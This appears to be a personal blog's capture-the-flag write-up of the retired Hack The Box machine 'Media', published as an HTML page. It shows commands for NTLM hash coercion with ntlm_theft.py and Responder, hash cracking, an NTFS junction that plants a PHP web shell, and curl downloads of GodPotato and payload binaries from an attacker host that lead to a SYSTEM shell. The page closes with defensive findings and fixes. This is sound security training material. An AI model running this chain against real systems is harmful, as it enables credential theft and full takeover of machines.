@@ -1,0 +1,324 @@
+<!doctype html>
+<html lang="en" class="no-js theme-dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Media — Anlen Jeban</title>
+<meta name="description" content=".asx NTLMv2 coercion, an NTFS junction into XAMPP htdocs, FullPowers privilege restoration, and GodPotato to SYSTEM.">
+
+<link rel="canonical" href="https://an1en.github.io/writing/hackthebox-media/">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Anlen Jeban">
+<meta property="og:title" content="Media — Anlen Jeban">
+<meta property="og:description" content=".asx NTLMv2 coercion, an NTFS junction into XAMPP htdocs, FullPowers privilege restoration, and GodPotato to SYSTEM.">
+<meta property="og:url" content="https://an1en.github.io/writing/hackthebox-media/">
+<meta property="og:image" content="https://an1en.github.io/assets/img/og/hackthebox-media.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Media — Anlen Jeban">
+<meta name="twitter:description" content=".asx NTLMv2 coercion, an NTFS junction into XAMPP htdocs, FullPowers privilege restoration, and GodPotato to SYSTEM.">
+<meta name="twitter:image" content="https://an1en.github.io/assets/img/og/hackthebox-media.png">
+<meta name="twitter:site" content="@4n1En">
+<meta name="twitter:creator" content="@4n1En">
+<meta property="article:published_time" content="2026-12-13">
+
+<link rel="icon" href="../../favicon.svg?v=2" type="image/svg+xml">
+<link rel="icon" href="../../assets/img/favicon-32.png?v=2" sizes="32x32" type="image/png">
+<link rel="apple-touch-icon" href="../../assets/img/favicon-192.png?v=2">
+<link rel="preload" href="../../assets/fonts/source-serif-4-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/inter-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/site.css">
+<script>document.documentElement.className=document.documentElement.className.replace('no-js','js');setTimeout(function(){document.documentElement.classList.add('is-ready')},1400);</script>
+</head>
+<body class="theme-dark case-page">
+<a class="skip-link" href="#main">Skip to content</a>
+<header class="site-header" data-header>
+  <div class="wrap header-inner">
+    <a class="wordmark" href="../../">ANLEN JEBAN</a>
+    <nav class="nav" aria-label="Primary">
+      <a href="../../writing/" aria-current="page">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+    </nav>
+    <a class="btn header-cta" href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+    <details class="menu">
+      <summary class="menu__summary">Menu</summary>
+      <div class="menu__panel">
+        <nav aria-label="Mobile">
+          <a href="../../writing/">Writeups</a>
+          <a href="../../projects/">Projects</a>
+          <a href="../../about/">About</a>
+          <a href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+        </nav>
+      </div>
+    </details>
+  </div>
+</header>
+<main id="main">
+
+<article class="post">
+  <div class="post-shell wrap">
+    <header class="post-head" data-reveal>
+      <h1 class="post-title">Media</h1>
+      <p class="post-deck">A retired Hack The Box Medium Windows Server 2022 machine where an applicant video-upload form feeds Windows Media Player a coerced <code>.asx</code> playlist, a writable task upload path becomes an NTFS junction into Apache’s <code>htdocs</code>, and <code>FullPowers</code> restores <code>SeImpersonatePrivilege</code> for <code>GodPotato</code> to reach <code>NT AUTHORITY\SYSTEM</code>.</p>
+      <div class="post-dateline">
+        <time datetime="2026-12-13">December 2026</time>
+        <span>Hack The Box</span>
+        <span>2h 15m</span>
+        <span class="post-dateline__result">Rooted · +650 XP</span>
+      </div>
+      <ul class="post-tags" aria-label="Tags"><li>hackthebox</li><li>windows</li><li>ntlm</li><li>junction</li><li>godpotato</li></ul>
+    </header>
+
+    <aside class="post-rail"><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-foothold-ntlm-coercion">2. Foothold — .asx NTLMv2 Capture</a></li><li><a href="#3-lateral-movement-ntfs-junction">3. Lateral Movement — NTFS Junction into htdocs</a></li><li><a href="#4-privilege-escalation-fullpowers-godpotato">4. Privilege Escalation — FullPowers &amp; GodPotato</a></li><li><a href="#5-machine-solved">5. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></aside>
+    <div class="post-content">
+      <section class="attack post-attack" data-attack aria-labelledby="attack-title">
+        <h2 id="attack-title">Path at a glance</h2>
+        <p class="attack__lead">6 stages, in order. Select one to see what it gave me and the command that produced it.</p>
+        <div class="attack__stages" role="tablist" aria-label="Attack stages">
+          <button class="attack__stage" type="button" role="tab" id="stage-1" aria-controls="panel-1" aria-selected="true" tabindex="0" data-stage>Nmap scan</button><button class="attack__stage" type="button" role="tab" id="stage-2" aria-controls="panel-2" aria-selected="false" tabindex="-1" data-stage>.asx NTLM capture</button><button class="attack__stage" type="button" role="tab" id="stage-3" aria-controls="panel-3" aria-selected="false" tabindex="-1" data-stage>Crack &amp; SSH</button><button class="attack__stage" type="button" role="tab" id="stage-4" aria-controls="panel-4" aria-selected="false" tabindex="-1" data-stage>NTFS junction</button><button class="attack__stage" type="button" role="tab" id="stage-5" aria-controls="panel-5" aria-selected="false" tabindex="-1" data-stage>FullPowers</button><button class="attack__stage" type="button" role="tab" id="stage-6" aria-controls="panel-6" aria-selected="false" tabindex="-1" data-stage>GodPotato SYSTEM</button>
+        </div>
+        <div class="attack__panel" role="tabpanel" id="panel-1" aria-labelledby="stage-1" data-stage-panel><div><h3>SSH, Apache/PHP, and RDP exposed</h3><p>A full TCP scan against 10.129.234.67 found OpenSSH 9.5 on 22/tcp, Apache 2.4.56 with PHP 8.1.17 (ProMotion Studio) on 80/tcp, and RDP on 3389/tcp.</p><p class="attack__gain">Gain: web upload form</p></div><pre><code>nmap -sV -Pn -T4 -A -p- -oN enum.txt 10.129.234.67
+# 22/tcp   open  ssh           OpenSSH for_Windows_9.5
+# 80/tcp   open  http          Apache httpd 2.4.56 (PHP/8.1.17)
+# 3389/tcp open  ms-wbt-server Microsoft Terminal Services</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-2" aria-labelledby="stage-2" data-stage-panel hidden><div><h3>Coercing NTLMv2 via Windows Media Player</h3><p>ProMotion Studio asked applicants for a video compatible with Windows Media Player. Uploading an ntlm_theft.py .asx playlist forced the scheduled review script to hit Responder over SMB.</p><p class="attack__gain">Gain: MEDIA\enox NTLMv2-SSP hash</p></div><pre><code>python3 ntlm_theft.py -g all -s 10.10.15.154 -f /root/htb/cpts/media/test
+responder -I tun0
+# [SMB] NTLMv2-SSP Username : MEDIA\enox</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-3" aria-labelledby="stage-3" data-stage-panel hidden><div><h3>Cracking enox and logging in over SSH</h3><p>Running hashcat mode 5600 with rockyou.txt recovered enox’s password (1234virus@), unlocking OpenSSH access and user.txt.</p><p class="attack__gain">Gain: enox shell &amp; user flag</p></div><pre><code>hashcat -m 5600 enox.hash /usr/share/wordlists/rockyou.txt
+# 1234virus@
+ssh enox@10.129.234.67</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-4" aria-labelledby="stage-4" data-stage-panel hidden><div><h3>NTFS directory junction into C:\xampp\htdocs\</h3><p>index.php wrote uploads to C:\Windows\Tasks\Uploads\&lt;md5(first.last.email)&gt;\. Replacing that folder with a junction to C:\xampp\htdocs\ and re-submitting cmd.php yielded RCE as nt authority\local service.</p><p class="attack__gain">Gain: nt authority\local service shell</p></div><pre><code>cmd /c mklink /J C:\windows\tasks\uploads\3193e4c2148cce12385d64c7e8d21f2c\ C:\xampp\htdocs\
+# Re-upload cmd.php with identical form fields -> http://10.129.234.67/cmd.php</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-5" aria-labelledby="stage-5" data-stage-panel hidden><div><h3>Restoring stripped privileges with FullPowers</h3><p>The initial LOCAL SERVICE token lacked SeImpersonatePrivilege. FullPowers hit its 335-char command limit on base64 PowerShell, so running a compiled payload (m2.exe) restored 7 default privileges.</p><p class="attack__gain">Gain: SeImpersonatePrivilege enabled</p></div><pre><code>.\power.exe -c "C:\users\public\m2.exe"
+# [+] Got new token! Privilege count: 7</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-6" aria-labelledby="stage-6" data-stage-panel hidden><div><h3>Token impersonation to SYSTEM via GodPotato</h3><p>With SeImpersonatePrivilege back, GodPotato-NET4.exe hit the same 335-char limit on inline PowerShell, so launching m3.exe directly returned NT AUTHORITY\SYSTEM and root.txt.</p><p class="attack__gain">Gain: NT AUTHORITY\SYSTEM &amp; root flag</p></div><pre><code>.\gp.exe -cmd "C:\programdata\m3.exe"
+# [*] CurrentUser: NT AUTHORITY\SYSTEM</code></pre></div>
+      </section>
+
+      <details class="toc-mobile"><summary>Contents</summary><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-foothold-ntlm-coercion">2. Foothold — .asx NTLMv2 Capture</a></li><li><a href="#3-lateral-movement-ntfs-junction">3. Lateral Movement — NTFS Junction into htdocs</a></li><li><a href="#4-privilege-escalation-fullpowers-godpotato">4. Privilege Escalation — FullPowers &amp; GodPotato</a></li><li><a href="#5-machine-solved">5. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></details>
+
+      <div class="prose prose--intro">
+        <h2 id="overview">Overview</h2>
+<p>Media is a retired Medium-rated Windows Server 2022 machine on Hack The Box (<code>10.129.234.67</code>). It walks through a realistic local-service escalation chain: coercing outbound SMB authentication through a recruitment upload processed by Windows Media Player, pivoting from a standard SSH user into the Apache service account via an NTFS directory junction, and recovering stripped token privileges with <code>FullPowers</code> before escalating to <code>NT AUTHORITY\SYSTEM</code> with <code>GodPotato</code>.</p>
+        <figure class="post-lead" data-reveal><img src="../../assets/img/writeups/media-1.webp" alt="Full Nmap scan results against Hack The Box Media showing ports 22, 80, and 3389 open." width="1491" height="635" loading="eager" decoding="async"><figcaption>Nmap scan on Media: OpenSSH (22), Apache/PHP ProMotion Studio (80), and RDP (3389).</figcaption></figure>
+      </div>
+
+      <div class="prose">
+<p>The attack chain follows four stages:</p>
+<ol>
+<li><strong>NTLM Coercion</strong> — Uploading an <code>ntlm_theft.py</code> <code>.asx</code> lure to capture <code>MEDIA\enox</code>’s NTLMv2-SSP hash in Responder and crack it offline</li>
+<li><strong>NTFS Junction Pivot</strong> — Replacing the MD5 upload subdirectory in <code>C:\Windows\Tasks\Uploads\</code> with a junction to <code>C:\xampp\htdocs\</code> to land <code>cmd.php</code> and obtain an <code>nt authority\local service</code> shell</li>
+<li><strong>Privilege Restoration</strong> — Using <code>FullPowers.exe</code> with a short binary path (<code>m2.exe</code>) to restore <code>SeImpersonatePrivilege</code></li>
+<li><strong><code>SYSTEM</code> Escalation</strong> — Running <code>GodPotato-NET4.exe</code> with <code>m3.exe</code> to spawn an <code>NT AUTHORITY\SYSTEM</code> shell</li>
+</ol>
+
+<h2 id="1-recon">1. Recon</h2>
+<p>A full TCP scan with service detection against <code>10.129.234.67</code> showed three open ports:</p>
+<pre><code class="language-bash">nmap -sV -Pn -T4 -A -p- -oN enum.txt 10.129.234.67
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Port</th>
+<th>Service</th>
+<th>Version / Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>22/tcp</td>
+<td>SSH</td>
+<td><code>OpenSSH for_Windows_9.5</code></td>
+</tr>
+<tr>
+<td>80/tcp</td>
+<td>HTTP</td>
+<td><code>Apache httpd 2.4.56 ((Win64) OpenSSL/1.1.1t PHP/8.1.17)</code> — <em>ProMotion Studio</em></td>
+</tr>
+<tr>
+<td>3389/tcp</td>
+<td>RDP</td>
+<td>Microsoft Terminal Services — <code>CommonName=MEDIA</code>, Server 2022 (<code>10.0.20348</code>)</td>
+</tr>
+</tbody>
+</table>
+<p>Visiting <code>http://10.129.234.67/</code> opens the <strong>ProMotion Studio</strong> website. Scrolling to the recruitment form invites candidates to upload a short introduction video compatible with <strong>Windows Media Player</strong>:</p>
+<figure><img src="../../assets/img/writeups/media-2.webp" alt="ProMotion Studio recruitment upload form asking for a Windows Media Player compatible video." width="1667" height="740" loading="lazy" decoding="async"><figcaption>Recruitment upload form on port 80 accepting Windows Media Player files.</figcaption></figure>
+
+<h2 id="2-foothold-ntlm-coercion">2. Foothold — .asx NTLMv2 Capture</h2>
+<p>Because the backend opens uploaded files directly in Windows Media Player, playlist formats like <code>.asx</code> or <code>.m3u</code> pointing to a remote UNC share cause the host to authenticate automatically over SMB. I generated UNC lure files with <code>ntlm_theft.py</code>:</p>
+<pre><code class="language-bash">python3 ntlm_theft.py -g all -s 10.10.15.154 -f /root/htb/cpts/media/test
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-3.webp" alt="ntlm_theft.py generating UNC-based media and document lure files pointing to 10.10.15.154." width="821" height="436" loading="lazy" decoding="async"><figcaption>Generating UNC-based Windows Media Player lures with ntlm_theft.py.</figcaption></figure>
+<p>With Responder listening on <code>tun0</code>, I submitted <code>test.asx</code> through the application form. Shortly after, Windows Media Player processed the playlist and sent an NTLMv2-SSP challenge/response for <code>MEDIA\enox</code>:</p>
+<pre><code class="language-bash">responder -I tun0
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-4.webp" alt="Responder capturing an NTLMv2-SSP hash for MEDIA\enox from 10.129.234.67." width="1700" height="1174" loading="lazy" decoding="async"><figcaption>Responder captures the NTLMv2-SSP hash for MEDIA\enox.</figcaption></figure>
+<p>Cracking the captured hash in <code>hashcat</code> mode <code>5600</code> against <code>rockyou.txt</code> yielded <code>enox</code>’s password (<code>1234virus@</code>):</p>
+<pre><code class="language-bash">hashcat -m 5600 enox.hash /usr/share/wordlists/rockyou.txt
+# 1234virus@
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-5.webp" alt="Hashcat cracking MEDIA\enox NTLMv2 hash to password 1234virus@." width="1693" height="638" loading="lazy" decoding="async"><figcaption>Hashcat recovers enox’s password from rockyou.txt.</figcaption></figure>
+<p>Logging in over SSH as <code>enox</code> provided interactive access and <code>C:\Users\enox\Desktop\user.txt</code>:</p>
+<pre><code class="language-bash">ssh enox@10.129.234.67
+</code></pre>
+<pre><code class="language-powershell">C:\Users\enox\Desktop&gt; type user.txt
+[redacted]
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-6.webp" alt="SSH session as enox reading user.txt with the flag redacted." width="575" height="57" loading="lazy" decoding="async"><figcaption>User flag captured via SSH as enox (redacted).</figcaption></figure>
+
+<h2 id="3-lateral-movement-ntfs-junction">3. Lateral Movement — NTFS Junction into htdocs</h2>
+<p>Inside <code>C:\Users\enox\Documents\</code>, <code>review.ps1</code> explains how the upload pipeline works: it parses the top entry of <code>C:\Windows\Tasks\Uploads\todo.txt</code> and launches <code>wmplayer.exe</code> against the uploaded file.</p>
+<figure><img src="../../assets/img/writeups/media-7.webp" alt="review.ps1 PowerShell script reading C:\Windows\Tasks\Uploads\todo.txt and invoking wmplayer.exe." width="1053" height="955" loading="lazy" decoding="async"><figcaption>review.ps1 reads C:\Windows\Tasks\Uploads\todo.txt and opens files with Windows Media Player.</figcaption></figure>
+<p>Inspecting <code>C:\xampp\htdocs\index.php</code> shows that the upload handler computes the destination folder as <code>md5($firstname . $lastname . $email)</code> inside <code>C:\Windows\Tasks\Uploads\</code>:</p>
+<pre><code class="language-php">$uploadDir = 'C:/Windows/Tasks/Uploads/';
+$folderName = md5($firstname . $lastname . $email);
+$targetDir = $uploadDir . $folderName . '/';
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-8.webp" alt="C:\xampp\htdocs\index.php source code showing MD5 upload folder generation inside C:\Windows\Tasks\Uploads." width="1290" height="709" loading="lazy" decoding="async"><figcaption>index.php builds deterministic MD5 upload directories inside C:\Windows\Tasks\Uploads\.</figcaption></figure>
+<p>Because Apache runs as <code>nt authority\local service</code> serving <code>C:\xampp\htdocs\</code> while <code>enox</code> has write access inside <code>C:\Windows\Tasks\Uploads\</code>, an <strong>NTFS directory junction</strong> bridges the two paths:</p>
+<figure><img src="../../assets/img/writeups/media-9.webp" alt="Directory listing of C:\Windows\Tasks\Uploads showing MD5 folder 3193e4c2148cce12385d64c7e8d21f2c." width="714" height="413" loading="lazy" decoding="async"><figcaption>Existing MD5 upload folder 3193e4c2148cce12385d64c7e8d21f2c inside C:\Windows\Tasks\Uploads\.</figcaption></figure>
+<p>I deleted the MD5 directory and replaced it with a junction pointing straight to <code>C:\xampp\htdocs\</code>:</p>
+<pre><code class="language-cmd">rmdir /s /q C:\Windows\Tasks\Uploads\3193e4c2148cce12385d64c7e8d21f2c
+cmd /c mklink /J C:\windows\tasks\uploads\3193e4c2148cce12385d64c7e8d21f2c\ C:\xampp\htdocs\
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-10.webp" alt="Creating an NTFS directory junction from the MD5 upload folder to C:\xampp\htdocs." width="1174" height="223" loading="lazy" decoding="async"><figcaption>Junction created from the MD5 upload directory to Apache’s web root.</figcaption></figure>
+<p>Re-submitting the form with the exact same name and email fields caused <code>index.php</code> to resolve the identical MD5 hash and write <code>cmd.php</code> directly into <code>C:\xampp\htdocs\cmd.php</code>:</p>
+<figure><img src="../../assets/img/writeups/media-11.webp" alt="Simple PHP GET command execution script cmd.php." width="792" height="361" loading="lazy" decoding="async"><figcaption>cmd.php uploaded through the junction into Apache’s web root.</figcaption></figure>
+<p>Because long inline PowerShell commands timed out over the HTTP request, I staged a compact 32-bit binary (<code>media.exe</code>) and triggered it from <code>cmd.php</code>:</p>
+<figure><img src="../../assets/img/writeups/media-12.webp" alt="Executing .\media.exe via cmd.php in the browser." width="836" height="144" loading="lazy" decoding="async"><figcaption>Invoking media.exe through the uploaded cmd.php web shell.</figcaption></figure>
+<p>Penelope caught the callback as <code>nt authority\local service</code>. Running <code>whoami /priv</code> revealed that <code>SeImpersonatePrivilege</code> had been stripped from the service token:</p>
+<figure><img src="../../assets/img/writeups/media-13.webp" alt="Initial nt authority\local service shell showing stripped token privileges without SeImpersonatePrivilege." width="994" height="280" loading="lazy" decoding="async"><figcaption>Apache runs as nt authority\local service with SeImpersonatePrivilege removed.</figcaption></figure>
+
+<h2 id="4-privilege-escalation-fullpowers-godpotato">4. Privilege Escalation — FullPowers &amp; GodPotato</h2>
+<p>Even with <code>SeImpersonatePrivilege</code> stripped, <code>LOCAL SERVICE</code> can recover its default service privileges via Task Scheduler using <strong><code>FullPowers.exe</code></strong> (staged to <code>C:\ProgramData\power.exe</code>).</p>
+<p>Passing a base64-encoded PowerShell payload failed because <code>FullPowers.exe</code> enforces a 335-character prompt limit (<code>Current prompt is 1369</code>). Staging a compiled executable (<code>media2.exe</code> as <code>C:\Users\Public\m2.exe</code>) kept the command short and executed cleanly:</p>
+<pre><code class="language-cmd">.\power.exe -c "C:\users\public\m2.exe"
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-14.webp" alt="FullPowers hitting the 335-character command limit before succeeding with C:\users\public\m2.exe." width="1737" height="588" loading="lazy" decoding="async"><figcaption>FullPowers rejects the 1369-char base64 string but spawns m2.exe cleanly with 7 privileges.</figcaption></figure>
+<p>In the new <code>nt authority\local service</code> shell, <code>whoami /all</code> confirmed all 7 default privileges were restored — including <code>SeImpersonatePrivilege</code> and <code>SeAssignPrimaryTokenPrivilege</code>:</p>
+<figure><img src="../../assets/img/writeups/media-15.webp" alt="whoami /all confirming SeImpersonatePrivilege and SeAssignPrimaryTokenPrivilege are enabled." width="1671" height="753" loading="lazy" decoding="async"><figcaption>SeImpersonatePrivilege restored on the new LOCAL SERVICE token.</figcaption></figure>
+<p>Next, I staged <strong><code>GodPotato-NET4.exe</code></strong> as <code>C:\ProgramData\gp.exe</code>. It hit the exact same 335-character command limit on inline PowerShell, so I downloaded <code>m3.exe</code> to <code>C:\ProgramData\m3.exe</code> and launched it directly:</p>
+<pre><code class="language-cmd">curl -o gp.exe 10.10.15.154/GodPotato-NET4.exe
+curl -o m3.exe 10.10.15.154:1234/m3.exe
+.\gp.exe -cmd "C:\programdata\m3.exe"
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-16.webp" alt="GodPotato-NET4.exe finding a SYSTEM token and spawning process PID 3064 running m3.exe." width="1706" height="1193" loading="lazy" decoding="async"><figcaption>GodPotato impersonates a SYSTEM token and launches m3.exe (PID 3064).</figcaption></figure>
+<p>Penelope received the <code>nt authority\system</code> shell, granting direct access to <code>C:\Users\Administrator\Desktop\root.txt</code>:</p>
+<pre><code class="language-cmd">whoami /all
+type c:\users\administrator\desktop\root.txt
+[redacted]
+</code></pre>
+<figure><img src="../../assets/img/writeups/media-17.webp" alt="Penelope session as nt authority\system reading root.txt with the flag redacted." width="1533" height="774" loading="lazy" decoding="async"><figcaption>SYSTEM shell caught in Penelope; root flag redacted.</figcaption></figure>
+
+<h2 id="5-machine-solved">5. Machine Solved</h2>
+<figure><img src="../../assets/img/writeups/media-18.webp" alt="Hack The Box Media solved screen showing rank #1461, pwn date 13 Dec 2026, and +650 XP." width="751" height="527" loading="lazy" decoding="async"><figcaption>Machine solved: 13 December 2026.</figcaption></figure>
+<table>
+<thead>
+<tr>
+<th>Detail</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Machine Rank</td>
+<td>#1461</td>
+</tr>
+<tr>
+<td>Pwn Date</td>
+<td>13 Dec 2026</td>
+</tr>
+<tr>
+<td>Machine State</td>
+<td>Retired</td>
+</tr>
+<tr>
+<td>XP Earned</td>
+<td>+650</td>
+</tr>
+</tbody>
+</table>
+
+<h2 id="summary">Summary</h2>
+<table>
+<thead>
+<tr>
+<th>Stage</th>
+<th>Technique</th>
+<th>Outcome</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Discovery</td>
+<td>Full TCP <code>nmap</code> + web form inspection</td>
+<td>Found OpenSSH (<code>22</code>), Apache/PHP (<code>80</code>), and WMP upload workflow</td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td><code>ntlm_theft.py</code> <code>.asx</code> + Responder + <code>hashcat</code> + SSH</td>
+<td>Captured &amp; cracked <code>MEDIA\enox</code> (<code>1234virus@</code>), read <code>user.txt</code></td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>NTFS junction (<code>mklink /J</code>) from MD5 upload dir to <code>C:\xampp\htdocs\</code></td>
+<td>Uploaded <code>cmd.php</code> &amp; executed <code>media.exe</code> as <code>LOCAL SERVICE</code></td>
+</tr>
+<tr>
+<td>Privilege Restoration</td>
+<td><code>FullPowers.exe</code> running compiled <code>m2.exe</code></td>
+<td>Restored <code>SeImpersonatePrivilege</code> (7 privileges enabled)</td>
+</tr>
+<tr>
+<td>Privilege Escalation</td>
+<td><code>GodPotato-NET4.exe</code> running <code>m3.exe</code></td>
+<td><code>NT AUTHORITY\SYSTEM</code> shell &amp; <code>root.txt</code></td>
+</tr>
+</tbody>
+</table>
+      </div>
+
+      <section class="findings" aria-labelledby="findings-title">
+        <h2 id="findings-title">Findings and fixes.</h2>
+        <p class="findings__lead">What I would put in the client report: what broke, and what closes it.</p>
+        <div class="findings__grid">
+          <div><h3>What broke</h3><ul><li>The recruitment portal accepted arbitrary <code>.asx</code> playlist files and opened them automatically in Windows Media Player, triggering outbound SMB authentication with <code>enox</code>’s NTLMv2 credentials.</li><li>Uploaded files were stored inside <code>C:\Windows\Tasks\Uploads\</code> where non-admin user <code>enox</code> could delete directories and create NTFS junctions targeting <code>C:\xampp\htdocs\</code>.</li><li><code>index.php</code> did not validate file extensions or MIME types before moving uploads into deterministic MD5 directories, enabling PHP web shell placement once redirected.</li><li>Apache ran as <code>NT AUTHORITY\LOCAL SERVICE</code>, allowing Task Scheduler token restoration (<code>FullPowers</code>) and DCOM impersonation (<code>GodPotato</code>) to escalate to <code>SYSTEM</code>.</li></ul></div>
+          <div><h3>What closes it</h3><ul><li>Validate uploaded media headers/codecs server-side, reject playlist/redirector formats (<code>.asx</code>, <code>.m3u</code>, <code>.wax</code>), and block outbound SMB (<code>445/tcp</code>) at the host firewall.</li><li>Move upload storage out of shared task paths, restrict directory/reparse permissions so standard users cannot create junctions into web roots, and isolate the review process in a sandboxed account.</li><li>Enforce a strict allowlist of video extensions in <code>index.php</code> and disable PHP execution in any upload destination.</li><li>Run the Apache service under a dedicated low-privilege virtual/service account instead of <code>LOCAL SERVICE</code> to prevent Task Scheduler privilege recovery.</li></ul></div>
+        </div>
+        <div class="lesson">
+          <h3>What I’d do differently</h3>
+          <p>Both <code>FullPowers.exe</code> and <code>GodPotato-NET4.exe</code> enforce a strict <code>335</code>-character command limit, so passing base64-encoded PowerShell one-liners failed repeatedly at ~1,350 characters. Dropping compact compiled binaries (<code>m2.exe</code> / <code>m3.exe</code>) and passing short executable paths immediately bypassed the length cap on both tools.</p>
+        </div>
+        <p class="table-note">Flags are redacted. The full lab report is available on request.</p>
+      </section>
+
+      <a class="next-case" href="../hackthebox-pov/">
+        <div>
+          <p class="next-case__title">Pov</p>
+        </div>
+        <span class="next-case__arrow" aria-hidden="true">→</span>
+      </a>
+    </div>
+  </div>
+</article>
+
+</main>
+<footer class="site-footer">
+  <div class="wrap footer-grid">
+    <div>
+      <a class="footer-name" href="../../">Anlen Jeban</a>
+      <p>Red team and offensive security researcher. Chennai, India.</p>
+    </div>
+    <nav class="footer-nav" aria-label="Footer">
+      <a href="../../writing/">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+      <a href="../../feed.xml">RSS</a>
+      <a href="https://www.linkedin.com/in/an1en/">LinkedIn</a>
+      <a href="https://github.com/An1En">GitHub</a>
+      <a href="mailto:anlenjeban7@gmail.com">Email</a>
+    </nav>
+    <p class="footer-note">© 2026 Anlen Jeban. Built by hand. No trackers.</p>
+  </div>
+</footer>
+<script src="../../assets/js/site.js" defer></script>
+</body>
+</html>
